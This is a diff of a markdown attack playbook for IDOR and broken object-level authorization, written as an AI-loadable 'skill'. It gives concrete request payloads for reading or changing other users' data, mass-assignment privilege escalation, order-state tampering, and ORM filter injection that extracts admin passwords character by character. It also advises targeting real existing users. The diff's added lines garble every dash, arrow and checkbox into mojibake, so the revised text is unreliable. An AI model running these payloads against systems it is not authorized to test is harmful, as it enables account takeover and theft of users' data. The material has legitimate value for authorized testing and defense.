@@ -1,10 +1,11 @@
----
+﻿---
 name: idor-broken-object-authorization
+cwe: [CWE-639]
 description: >-
   IDOR and broken object authorization testing playbook. Use when requests expose object identifiers, tenant boundaries, writable fields, or missing object-level authorization checks.
 ---
 
-# SKILL: IDOR / Broken Object Level Authorization — Expert Attack Playbook
+# SKILL: IDOR / Broken Object Level Authorization â€” Expert Attack Playbook
 
 > **AI LOAD INSTRUCTION**: IDOR is the #1 bug bounty finding. This skill covers non-obvious IDOR surfaces, all attack vectors (not just URL params), A-B testing methodology, BOLA vs BFLA distinction, chaining IDOR to higher impact, and what testers repeatedly miss.
 
@@ -26,7 +27,7 @@ description: >-
 
 ## 2. WHERE TO FIND OBJECT IDs (ALL LOCATIONS)
 
-Don't stop at URL path parameters — IDs appear in:
+Don't stop at URL path parameters â€” IDs appear in:
 
 ```
 URL path:        GET /api/v1/users/1234/profile
@@ -54,7 +55,7 @@ Step 2: Perform all actions as UserA, capture all requests
 Step 3: Note every object ID created or accessed by UserA
 Step 4: Authenticate as UserB
 Step 5: Replay UserA's requests using UserB's session token
-Step 6: If UserB can read/modify UserA's data → BOLA confirmed
+Step 6: If UserB can read/modify UserA's data â†’ BOLA confirmed
 
 Victim matters: for real bugs, target existing users, not test accounts.
 Report evidence: show UserA owns the resource, UserB accessed it.
@@ -66,12 +67,12 @@ Report evidence: show UserA owns the resource, UserB accessed it.
 
 | ID Pattern | Example | Notes |
 |---|---|---|
-| Sequential int | `id=1001` → `id=1002` | Easy prediction, high hit rate |
+| Sequential int | `id=1001` â†’ `id=1002` | Easy prediction, high hit rate |
 | UUID v4 | `550e8400-...` | Need to find UUID from other endpoints |
 | UUID v1 | Clock-based UUID | Time-predictable! Extract timestamp/MAC |
 | GUIDs from own data | See in responses | Collect all UUIDs from your own account data first |
 | Hashed IDs | `md5(user_id)` | Try hashing sequential ints |
-| Encoded IDs | base64(`{"id":1001}`) | Decode → modify → re-encode |
+| Encoded IDs | base64(`{"id":1001}`) | Decode â†’ modify â†’ re-encode |
 | Compound IDs | `/api/users/1/orders/5` | Both IDs may be independently verifiable |
 
 ---
@@ -80,19 +81,19 @@ Report evidence: show UserA owns the resource, UserB accessed it.
 
 **Horizontal**: UserA accesses UserB's data (same privilege level)
 ```
-GET /api/account/1234/statement     ← you are user 5678
+GET /api/account/1234/statement     â† you are user 5678
 ```
 
 **Vertical**: Low-priv user accesses admin-only functions
 ```
-POST /api/admin/users/delete        ← normal user calling admin endpoint
+POST /api/admin/users/delete        â† normal user calling admin endpoint
 GET /api/admin/all-users
 PUT /api/users/1234/role {"role":"admin"}
 ```
 
 **Combined**: Low-priv IDOR that grants privilege escalation
 ```
-GET /api/v1/users/1/details → read admin user's auth token
+GET /api/v1/users/1/details â†’ read admin user's auth token
 ```
 
 ---
@@ -102,11 +103,11 @@ GET /api/v1/users/1/details → read admin user's auth token
 When `GET /resource/1234` is properly restricted, test ALL other verbs:
 
 ```http
-GET    /api/v1/users/UserA_ID    ← might be blocked
-POST   /api/v1/users/UserA_ID    ← different code path, might not check authz
-PUT    /api/v1/users/UserA_ID    ← update another user's data
-DELETE /api/v1/users/UserA_ID    ← delete another user's account
-PATCH  /api/v1/users/UserA_ID    ← partial update (often missed in authz checks)
+GET    /api/v1/users/UserA_ID    â† might be blocked
+POST   /api/v1/users/UserA_ID    â† different code path, might not check authz
+PUT    /api/v1/users/UserA_ID    â† update another user's data
+DELETE /api/v1/users/UserA_ID    â† delete another user's account
+PATCH  /api/v1/users/UserA_ID    â† partial update (often missed in authz checks)
 ```
 
 **Why this works**: Authorization logic is often implemented per-method, and developers forget edge cases.
@@ -117,11 +118,11 @@ PATCH  /api/v1/users/UserA_ID    ← partial update (often missed in authz check
 
 When `id=1234` is validated, try:
 ```
-id[]=1234&id[]=5678          ← array — app may use first or last
-id=5678&id=1234              ← duplicate — app may prefer first or last
-{"id": "1234"}               ← string vs int: might hit different code path
-{"id": [1234]}               ← array in JSON
-{"userId": 1234, "id": 5678} ← two ID fields — which is used for authz?
+id[]=1234&id[]=5678          â† array â€” app may use first or last
+id=5678&id=1234              â† duplicate â€” app may prefer first or last
+{"id": "1234"}               â† string vs int: might hit different code path
+{"id": [1234]}               â† array in JSON
+{"userId": 1234, "id": 5678} â† two ID fields â€” which is used for authz?
 ```
 
 **JSON Type Confusion**:
@@ -155,7 +156,7 @@ GET /api/v1/reports/all-users-activity
 ```
 
 ### How to Find Hidden Admin Endpoints
-1. Read JS bundles — admin routes often exposed in frontend code
+1. Read JS bundles â€” admin routes often exposed in frontend code
 2. Look at API docs (Swagger/OpenAPI) for "admin", "internal", "privileged" tags
 3. Enumerate `/api/v1/admin/**`, `/api/v1/manage/**`, `/api/v1/internal/**`
 4. Burp "Discover Content" on API base path
@@ -170,10 +171,10 @@ App checks permission on **object A** but doesn't check ownership of **reference
 **Example**:
 ```
 UserA has permission to read their own messages.
-GET /api/messages/1234 → checks: "does user own message 1234?" ✓
+GET /api/messages/1234 â†’ checks: "does user own message 1234?" âœ“
 
 But: messages have attachments.
-GET /api/attachments/5678 → doesn't check: "does attachment belong to message owned by user?"
+GET /api/attachments/5678 â†’ doesn't check: "does attachment belong to message owned by user?"
 ```
 
 Test: access attachments/sub-resources directly via their IDs without going through parent endpoint.
@@ -183,7 +184,7 @@ Test: access attachments/sub-resources directly via their IDs without going thro
 query {
   myProfile {
     followers {
-      privateEmail    ← accessing private field of OTHER users via relationship
+      privateEmail    â† accessing private field of OTHER users via relationship
     }
   }
 }
@@ -191,7 +192,7 @@ query {
 
 ---
 
-## 10. MASS ASSIGNMENT → PRIVILEGE ESCALATION
+## 10. MASS ASSIGNMENT â†’ PRIVILEGE ESCALATION
 
 When POST/PUT takes a JSON body, properties in the underlying model may be settable even if not in the official API docs:
 
@@ -201,15 +202,15 @@ POST /api/v1/register
   "username": "attacker",
   "email": "a@evil.com",
   "password": "password",
-  "role": "admin",          ← hidden field
-  "isAdmin": true,          ← hidden field
-  "verified": true,         ← skip email verification
-  "creditBalance": 9999     ← give self credits
+  "role": "admin",          â† hidden field
+  "isAdmin": true,          â† hidden field
+  "verified": true,         â† skip email verification
+  "creditBalance": 9999     â† give self credits
 }
 ```
 
 **How to find hidden fields**:
-1. Intercept admin "create user" vs normal "register" — diff the fields
+1. Intercept admin "create user" vs normal "register" â€” diff the fields
 2. Read API documentation for all possible fields
 3. Check source code if available (GitHub, JS bundles)
 4. Fuzz with Burp: add common property names and check for `200` vs `400`
@@ -220,18 +221,18 @@ POST /api/v1/register
 
 When resources have a status/state:
 ```
-order.status: pending → confirmed → shipped → delivered
+order.status: pending â†’ confirmed â†’ shipped â†’ delivered
 ```
 
 Test: Can you skip states?
 ```
-PUT /api/orders/1234 {"status": "delivered"}  ← from "pending"
-PUT /api/orders/1234 {"status": "refunded"}   ← from "pending" (skip shipped)
+PUT /api/orders/1234 {"status": "delivered"}  â† from "pending"
+PUT /api/orders/1234 {"status": "refunded"}   â† from "pending" (skip shipped)
 ```
 
 Can you set another user's order status?
 ```
-PUT /api/orders/UserA_order_id {"status": "cancelled"}  ← as UserB
+PUT /api/orders/UserA_order_id {"status": "cancelled"}  â† as UserB
 ```
 
 ---
@@ -239,33 +240,33 @@ PUT /api/orders/UserA_order_id {"status": "cancelled"}  ← as UserB
 ## 12. QUICK IDOR CHECKLIST
 
 ```
-□ Create 2 accounts (UserA + UserB)
-□ Map all API calls that contain object IDs (Burp History export filter)
-□ Test all HTTP verbs on each endpoint
-□ Test ID in all locations: path, body, header, query, cookie
-□ Try sequential IDs (−1, +1 from your own)
-□ Try UUIDs/GUIDs collected from your own account data
-□ Test sub-resources (attachments, comments, transactions)
-□ Test admin endpoints directly (BFLA)
-□ Test POST/PUT body for extra fields (mass assignment)
-□ Compare JSON response field count vs documented fields (hidden fields)
-□ Test state/status field modification
+â–¡ Create 2 accounts (UserA + UserB)
+â–¡ Map all API calls that contain object IDs (Burp History export filter)
+â–¡ Test all HTTP verbs on each endpoint
+â–¡ Test ID in all locations: path, body, header, query, cookie
+â–¡ Try sequential IDs (âˆ’1, +1 from your own)
+â–¡ Try UUIDs/GUIDs collected from your own account data
+â–¡ Test sub-resources (attachments, comments, transactions)
+â–¡ Test admin endpoints directly (BFLA)
+â–¡ Test POST/PUT body for extra fields (mass assignment)
+â–¡ Compare JSON response field count vs documented fields (hidden fields)
+â–¡ Test state/status field modification
 ```
 
 ---
 
-## 13. SYSTEMATIC IDOR TESTING — 8 CATEGORIES
+## 13. SYSTEMATIC IDOR TESTING â€” 8 CATEGORIES
 
 | # | Category | Test Method |
 |---|---|---|
-| 1 | Direct ID reference | Change numeric/UUID ID in URL: `/api/users/123` → `/api/users/124` |
+| 1 | Direct ID reference | Change numeric/UUID ID in URL: `/api/users/123` â†’ `/api/users/124` |
 | 2 | Predictable UUID | If UUIDs are v1 (time-based), adjacent IDs are calculable |
-| 3 | Batch/bulk operations | `/api/users/bulk?ids=123,456` — add other users' IDs |
+| 3 | Batch/bulk operations | `/api/users/bulk?ids=123,456` â€” add other users' IDs |
 | 4 | Export/download | Export endpoint leaks other users' data: `/export?user_id=*` |
 | 5 | Linked object IDOR | Change `order.address_id` to another user's address |
-| 6 | Resource replacement | Update own profile with another user's resource ID → overwrites |
-| 7 | Write IDOR | PUT/PATCH/DELETE with other user's ID — modify/delete their data |
-| 8 | Nested object | `/api/orgs/1/users/2` — change org ID to access other org's users |
+| 6 | Resource replacement | Update own profile with another user's resource ID â†’ overwrites |
+| 7 | Write IDOR | PUT/PATCH/DELETE with other user's ID â€” modify/delete their data |
+| 8 | Nested object | `/api/orgs/1/users/2` â€” change org ID to access other org's users |
 
 ### Testing Flow
 
@@ -291,16 +292,16 @@ PUT /api/orders/UserA_order_id {"status": "cancelled"}  ← as UserB
 
 # Character-by-character extraction:
 POST /api/users/
-{"username": "admin", "password__startswith": "a"}   → 200 (match)
-{"username": "admin", "password__startswith": "b"}   → 404 (no match)
+{"username": "admin", "password__startswith": "a"}   â†’ 200 (match)
+{"username": "admin", "password__startswith": "b"}   â†’ 404 (no match)
 # Iterate through charset for each position
 
 # Relational traversal:
 {"author__user__password__startswith": "a"}
-# Traverses: Author → User → password field
+# Traverses: Author â†’ User â†’ password field
 
 # On MySQL: ReDoS via regex
-{"email__regex": "^(a+)+$"}  → CPU spike if match exists
+{"email__regex": "^(a+)+$"}  â†’ CPU spike if match exists
 ```
 
 ### Prisma Filter Injection
@@ -330,7 +331,7 @@ GET /users?q[password_cont]=admin
 # Searches: WHERE password LIKE '%admin%'
 
 # Character extraction:
-GET /users?q[password_start]=a   → count results
-GET /users?q[password_start]=ab  → narrow down
+GET /users?q[password_start]=a   â†’ count results
+GET /users?q[password_start]=ab  â†’ narrow down
 # Tool: plormber (automated Ransack extraction)
 ```
